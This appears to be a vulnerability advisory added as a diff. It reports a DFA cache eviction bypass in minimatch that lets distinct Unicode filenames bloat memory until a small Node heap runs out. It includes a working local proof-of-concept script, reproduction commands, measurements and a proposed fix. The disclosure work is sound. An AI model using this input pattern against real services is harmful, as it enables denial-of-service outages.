@@ -1,0 +1,186 @@
+minimatch: DFA cache eviction bypass causes excessive memory retention in minimatch with fixed patterns
+
+### Summary
+
+minimatch's matching engine retains attacker-controlled Unicode characters in its DFA transition cache across calls, bypassing the intended eviction budget.
+
+The issue is reachable with fixed, trusted patterns and untrusted strings to match. The attacker does not need to control patterns or options.
+
+In local testing, four fixed patterns processing 6,400 synthetic filenames retained approximately 90 MB above baseline after garbage collection. A disposable Node process limited to a 64 MiB heap terminated with a fatal allocation error. A local correction to the eviction check prevented that termination.
+
+### Details
+
+The root cause is in @isaacs/nonrecursive-glob-match, whose matching engine is also bundled into minimatch.
+
+Data flow:
+Untrusted string → Minimatch.match() → Matcher.testUnchecked() → Dfa.next() → Dfa.#intern() → persistent transition map.
+
+DFA_BUDGET is set to 1 << 18. However, Dfa.#intern() checks this budget only after looking up an existing destination state:
+
+const key = stateKey(state)
+const found = this.#states.get(key)
+if (found) return found
+if (this.#size > DFA_BUDGET) this.#clear()
+
+When a destination state already exists, the early return skips eviction. Dfa.next() nevertheless stores previously unseen non-ASCII characters with d.next.set(c, n) and increments #size.
+
+Many different Unicode characters lead to the same existing states for the fixed patterns in the PoC. Consequently, their transition keys remain retained across calls after the intended budget is exceeded.
+
+Source:
+https://github.com/isaacs/nonrecursive-glob-match/blob/3746b98ee5eba0262863b8634bd1e0a7b2c22215/src/index.ts#L575
+
+Transition insertion:
+https://github.com/isaacs/nonrecursive-glob-match/blob/3746b98ee5eba0262863b8634bd1e0a7b2c22215/src/index.ts#L606
+
+Runtime reproduction:
+- minimatch 11.0.22: published bundled entry point and minimatch/raw.
+- minimatch 11.0.0: retained-cache growth also reproduced.
+- @isaacs/nonrecursive-glob-match 1.1.10: reproduced directly.
+- Linux, Node.js v24.22.3.
+
+The complete affected version range remains unconfirmed. No published fixed version was identified during this investigation.
+
+Moving the budget check before the existing-state return prevented the observed termination. The proposed patch and comparison evidence are attached.
+
+Crredits: Ryan Antunes (@RyanAntunes).
+Contact: ryan.antunes.msi@gmail.com.
+
+### Proof of concept
+
+### Environment
+
+Validated locally on Linux with Node.js v24.22.3.
+The following commands use Bash.
+
+### 1. Install the tested versions
+
+```sh
+mkdir minimatch-cache-repro
+cd minimatch-cache-repro
+npm init -y
+npm install --ignore-scripts --no-audit --no-fund minimatch@11.0.22 @isaacs/nonrecursive-glob-match@1.1.10
+```
+
+### 2. Save this code as poc.cjs
+
+```js
+// Local-only: no network requests or file writes.
+// Fixed trusted patterns; at most 6,400 synthetic names.
+const { Minimatch } = require(process.env.POC_MODULE || 'minimatch');
+const { performance } = require('node:perf_hooks');
+
+if (!global.gc) {
+  throw Error('Run with --expose-gc for retained-heap measurements');
+}
+
+const patterns = [
+  '@(*.txt|*.json)', '@(*.csv|*.tsv)',
+  '@(*.js|*.mjs)', '@(*.md|*.html)',
+];
+
+const matchers = patterns.map(p => new Minimatch(p));
+
+global.gc();
+const base = process.memoryUsage().heapUsed;
+const start = performance.now();
+
+let cp = 0x1000, maxNameBytes = 0, inputBytes = 0;
+
+for (let i = 0; i < 6400; i++) {
+  let name = '';
+
+  for (let j = 0; j < 50; j++) {
+    if (cp === 0xd800) cp = 0xe000;
+    name += String.fromCodePoint(cp++);
+  }
+
+  if (process.env.POC_CONTROL) {
+    name = i.toString(36).padStart(50, 'A');
+  }
+
+  name += '.txt';
+
+  const bytes = Buffer.byteLength(name);
+  maxNameBytes = Math.max(maxNameBytes, bytes);
+  inputBytes += bytes;
+
+  for (const m of matchers) m.match(name);
+
+  if ((i + 1) % 400 === 0) {
+    global.gc();
+    const heap = process.memoryUsage().heapUsed;
+
+    console.log(JSON.stringify({
+      names: i + 1,
+      codePoints: (i + 1) * 50,
+      heap,
+      retainedDelta: heap - base,
+      maxNameBytes,
+      inputBytes,
+      elapsedMs: Math.round(performance.now() - start),
+    }));
+
+    if (heap > 110 * 1024 * 1024) break;
+  }
+}
+```
+
+### 3. Run the Unicode case
+
+```sh
+node --expose-gc --max-old-space-size=192 poc.cjs
+```
+
+Observe retainedDelta after explicit garbage collection.
+
+Reference measurements from the validated run:
+- Names processed: 6,400.
+- Maximum name length: 204 UTF-8 bytes.
+- Total input: 1,246,208 bytes.
+- Retained heap above baseline: 90,083,880 bytes.
+
+Exact allocation totals depend on the runtime.
+
+### 4. Run the ASCII control in a fresh process
+
+```sh
+POC_CONTROL=1 node --expose-gc --max-old-space-size=192 poc.cjs
+```
+
+The control uses the same number of names and code points with a small alphabet. Its measured retained heap increase was 597,608 bytes.
+
+### 5. Compare the proposed correction
+
+The attached package includes apply-local-fix.cjs. From the extracted package directory:
+
+```sh
+npm install --ignore-scripts --no-audit --no-fund
+node apply-local-fix.cjs
+POC_MODULE=./minimatch-patched/index.js node --expose-gc --max-old-space-size=192 poc.cjs
+```
+
+The local correction moves the budget check before the existing-state return. It creates comparison copies without modifying node_modules.
+
+With the identical Unicode workload, retained heap above baseline was 13,582,000 bytes, with eviction visible during the run.
+
+### Additional availability evidence
+
+In a separate disposable child process with a 64 MiB heap limit and core dumps disabled, the original implementation terminated with SIGABRT after the 5,200-name sample:
+
+FATAL ERROR: CALL_AND_RETRY_LAST Allocation failed - JavaScript heap out of memory
+
+The locally patched minimatch completed all 6,400 names with exit code 0 under the same heap limit.
+
+This demonstrates termination under the tested memory constraint. It does not establish termination of a default multi-gigabyte Node process. No external service was tested.
+
+Original, control and patched-run logs are included in the attached evidence package.
+
+### Impact
+
+Availability impact through persistent memory retention in applications that reuse affected matchers while processing untrusted strings.
+
+An application may use fixed extension patterns to classify or validate user-supplied names. Distinct Unicode characters accumulate in the internal transition maps across calls, consuming the process's available heap.
+
+Process termination was demonstrated in a disposable Node process with a 64 MiB heap limit. Actual impact depends on the application's memory budget, number of reused matchers, input restrictions and process isolation. A single fixed DFA has a finite character alphabet; the finding is a bypass of the intended cache budget, not mathematically infinite growth.
+
+No confidentiality or integrity impact was demonstrated.
